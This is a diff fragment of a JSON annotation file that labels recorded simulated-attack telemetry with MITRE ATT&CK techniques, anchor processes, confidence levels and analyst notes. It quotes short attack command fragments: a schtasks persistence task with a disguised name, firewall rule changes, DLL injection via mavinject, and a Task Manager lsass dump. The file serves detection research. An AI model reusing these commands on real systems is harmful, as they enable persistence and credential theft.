+   "notes": "powershell e287 starts notepad then mavinject injecting T1055.dll into it (Sysmon 8 mavinject -> notepad); both children are descendants."
+  },
+  "psh_powershell_httplistener_2020-11-0204130683.json": {
+   "technique": "T1071.001",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "cd82-5f9f-f949",
+     "host": "WORKSTATION5",
+     "why": "only powershell in the file, hosting the HttpListener"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "No creations or 4104; the HTTP listener runs inside the sole powershell session cd82."
+  },
+  "psh_python_webserver_2020-10-2900161507.json": {
+   "technique": "T1071.001",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "advfirewall firewall add rule name=python.exe",
+     "host": "WORKSTATION5"
+    },
+    {
+     "type": "cmd",
+     "value": "-m http.server 8000",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "PowerShell (41e0-5f9a-3b36, no sequence in file) adds two netsh firewall rules for python.exe and starts python -m http.server 8000."
+  },
+  "psh_windows_vault_web_credentials_2020-10-2819191483.json": {
+   "technique": "T1555.004",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "fc5b-5f99-b233",
+     "host": "WORKSTATION5",
+     "why": "powershell (pid 2412) running the vault web-credential enumeration script"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "No Sysmon 1 or 4104 in the listing; only three sequence processes exist (powershell, Explorer, ctfmon). The psh_ test executes in powershell, so powershell fc5b-5f99-b233 is the attack process by elimination."
+  },
+  "rdp_interactive_taskmanager_lsass_dump_2020-09-22043748.json": {
+   "technique": "T1003.001",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "taskmgr.exe\" /4",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "medium",
+   "notes": "Attacker RDPs into WORKSTATION5 and launches Task Manager (two taskmgr.exe /4 processes from explorer) to dump lsass. RDP logon/session processes (LogonUI, rdpclip, dwm, TSTheme) are generic session plumbing and not anchored; the dump itself is not visible as a separate process."
+  },
+  "schtask_create_2020-12-1907003032.json": {
+   "technique": "T1053.005",
+   "anchors": [
+    {
+     "type": "cmd",
+     "value": "schtasks /create /F /tn \\Microsoft\\Windows\\SoftwareProtectionPlatform\\EventCacheManager",
+     "host": "WORKSTATION5"
+    }
+   ],
+   "confidence": "high",
+   "notes": "cmd.exe and schtasks.exe on WORKSTATION5 create a remote ONSTART task on WORKSTATION6; their parent powershell (e98f-5fdd-0497) has no sequence in the file. The task does not execute within the capture."
+  },
+  "schtask_modification_2020-12-1907505969.json": {
+   "technique": "T1053.005",
+   "anchors": [
+    {
+     "type": "guid",
+     "value": "f705-5fdd-a797",
+     "host": "WORKSTATION5",
+     "why": "elevated powershell (UAC consent.exe immediately before) launched from explorer at test start; generic command line"
+    }
+   ],
+   "confidence": "low",
+   "notes": "No schtasks.exe or task-modification command line and no 4104 blocks; the modification was presumably done via PowerShell cmdlets in one of the two WORKSTATION5 powershell sessions. Wireshark/dumpcap, MonitoringHost cscript and TiWorker are background."
+  }
+ }
+}
